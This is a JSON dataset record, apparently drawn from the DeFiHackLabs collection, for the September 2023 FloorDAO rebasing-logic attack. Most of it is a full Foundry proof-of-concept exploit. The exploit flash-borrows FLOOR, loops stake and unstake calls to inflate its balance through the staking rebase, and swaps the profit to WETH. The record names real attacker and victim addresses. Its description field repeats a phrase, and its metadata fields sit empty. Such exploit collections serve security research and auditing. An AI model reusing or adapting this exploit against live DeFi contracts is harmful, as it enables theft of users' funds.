@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230905_floordao",
+  "slug": "floordao_rebasinglogicis",
+  "vuln_type": "Rebasing logic issue",
+  "protocol_name": "FloorDAO",
+  "attack_date": "2023-09-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "FloorDAO - Rebasing logic issue - Lost: ~$40ETH - Lost: ~$40ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~40 eth\n// Attacker : https://etherscan.io/address/0x4453aed57c23a50d887a42ad0cd14ff1b819c750\n// Attack Contract : https://etherscan.io/address/0x6ce5a85cff4c70591da82de5eb91c3fa38b40595\n// Attacker Transaction : https://explorer.phalcon.xyz/tx/eth/0x1274b32d4dfacd2703ad032e8bd669a83f012dde9d27ed92e4e7da0387adafe4\n\n// @Analysis\n// https://twitter.com/PeckShieldAlert/status/1698962105058361392\n// https://medium.com/floordao/floor-post-mortem-incident-summary-september-5-2023-e054a2d5afa4\n\ninterface IFloorStaking {\n    function unstake(address _to, uint256 _amount, bool _trigger, bool _rebasing) external;\n    function stake(address _to, uint256 _amount, bool _rebasing, bool _claim) external returns (uint256);\n}\n\ninterface IsFloor is IERC20 {\n    function circulatingSupply() external returns (uint256);\n}\n\ncontract FloorStakingExploit is Test {\n    IERC20 floor = IERC20(0xf59257E961883636290411c11ec5Ae622d19455e);\n    IsFloor sFloor = IsFloor(0x164AFe96912099543BC2c48bb9358a095Db8e784);\n    IERC20 gFloor = IERC20(0xb1Cc59Fc717b8D4783D41F952725177298B5619d);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    uint256 flashAmount;\n    IFloorStaking staking = IFloorStaking(0x759c6De5bcA9ADE8A1a2719a31553c4B7DE02539);\n    Uni_Pair_V3 floorUniPool = Uni_Pair_V3(0xB386c1d831eED803F5e8F274A59C91c4C22EEAc0);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 18_068_772);\n\n        vm.label(address(floor), \"floor\");\n        vm.label(address(sFloor), \"sFloor\");\n        vm.label(address(gFloor), \"gFloor\");\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(staking), \"FloorStaking\");\n        vm.label(address(floorUniPool), \"Pool\");\n    }\n\n    function testExploit() public {\n        flashAmount = floor.balanceOf(address(floorUniPool)) - 1;\n        floorUniPool.flash(address(this), 0, flashAmount, \"\");\n\n        uint256 profitAmount = floor.balanceOf(address(this));\n        emit log_named_decimal_uint(\"floor token balance after exploit\", profitAmount, floor.decimals());\n        floorUniPool.swap(\n            address(this), false, int256(profitAmount), uint160(0xfFfd8963EFd1fC6A506488495d951d5263988d25), \"\"\n        );\n        emit log_named_decimal_uint(\"weth balance after swap\", WETH.balanceOf(address(this)), WETH.decimals());\n    }\n\n    function uniswapV3FlashCallback(uint256, /*fee0*/ uint256 fee1, bytes calldata) external {\n        uint256 i = 0;\n        while (i < 17) {\n            uint256 balanceAttacker = floor.balanceOf(address(this));\n            uint256 balanceStaking = floor.balanceOf(address(staking));\n            uint256 circulatingSupply = sFloor.circulatingSupply();\n            if (balanceAttacker + balanceStaking > circulatingSupply) {\n                floor.approve(address(staking), balanceAttacker);\n                staking.stake(address(this), balanceAttacker, false, true);\n                uint256 gFloorBalance = gFloor.balanceOf(address(this));\n                staking.unstake(address(this), gFloorBalance, true, false);\n                i += 1;\n            }\n        }\n\n        floor.transfer(msg.sender, flashAmount + fee1);\n    }\n\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external {\n        int256 amount = amount1Delta;\n        if (amount <= 0) {\n            amount = 0 - amount;\n        }\n        floor.transfer(msg.sender, uint256(amount));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-09/FloorDAO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$40ETH"
+  }
+}
